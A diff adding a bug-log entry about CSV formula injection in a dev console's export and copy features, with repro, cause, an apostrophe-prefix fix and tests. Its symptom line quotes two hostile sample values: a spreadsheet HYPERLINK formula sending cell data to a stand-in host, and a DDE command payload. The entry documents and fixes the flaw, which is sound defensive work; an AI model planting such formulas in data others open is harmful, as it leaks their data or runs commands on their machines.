@@ -67,6 +67,33 @@ Vidocq workspace convention: short id, date, symptom, minimal repro, cause hypot
   it has none: what the message needs to say which dialect is missing. The host is no longer shown. Moving
   `JdbcUrls` to `vidocq-runtime-spi`, which both modules require, would have published a new SPI type for one error
   message; the sub-protocol is one pattern and no second parser.
+
+## BUG-20261215-05 — The CSV exports of the dev console write a stored text that a spreadsheet runs as a formula
+
+- **Date**: 2026-12-15
+- **Status**: FIXED (`fix/noether-dev-csv-formula`)
+- **Module**: `vidocq-runtime-noether-persistence-extension-dev` (`Csv`, used by *Export CSV* of the JPQL tab and
+  *Export the page* of the Explore tab) and `vidocq-runtime-mansart-data-extension-dev` (`Csv`, `CsvActions`, *Export
+  CSV* and *Import CSV* of the JDQL tab), and `vidocq-runtime-devconsole-extension` (`rowsCsv` of `editor-core.js`,
+  the page's *Copy as CSV* of any table of rows)
+- **Symptom**: a value that a user of the application stored in a text attribute, such as
+  `=HYPERLINK("http://x/?d="&A1,"click")` or `=cmd|' /C calc'!A0`, is written as it is into the `text/csv` download,
+  or into the clipboard by *Copy as CSV*. A developer who opens the file in a spreadsheet, or pastes the rows into one,
+  gets the cell evaluated as a formula (CSV injection): a link that sends other cells away, or, on an old
+  spreadsheet, a command.
+- **Minimal repro**: `Csv.write` of the Noether panel with one column and the row `["=1+1"]`: the body is
+  `v\n=1+1\n`. The Mansart panel's export of a `Gizmo` named `=1+1` likewise writes `1,=1+1,...`, and `rowsCsv` of a
+  row `["=1+1"]` gives `=1+1`.
+- **Cause**: the three writers quoted a field for the separator, `"`, CR and LF only, and wrote every other text as
+  it is.
+- **Fix**: a text that starts with `=`, `+`, `-`, `@`, their fullwidth forms, a tab or a carriage return, after any
+  characters up to U+0020 and apostrophes, is written with a `'` first, then quoted as before. A number or a boolean
+  is never changed (`-5` stays `-5`); a text that reads as a negative number is a text (`'-1`); the Noether panel
+  writes `NaN` and the infinities as text (`'-Infinity`), as Mansart already did. The Mansart import removes that `'`
+  from a field where it is followed by what an export prefixes, so that an export imports back as it was (`''=x`
+  reads as `'=x`). The Noether panel has no import. The rule is stated once, in the dev console's panel contract
+  (`dev-console-panels.adoc#csv-formulas`), which the extensions' pages and *Copy as CSV* refer to. Tests: Noether
+  `CsvTest`, Mansart `CsvTest` and `CsvActionsTest` (round trip), devconsole `RowsCoreTest`.
 ---
 
 
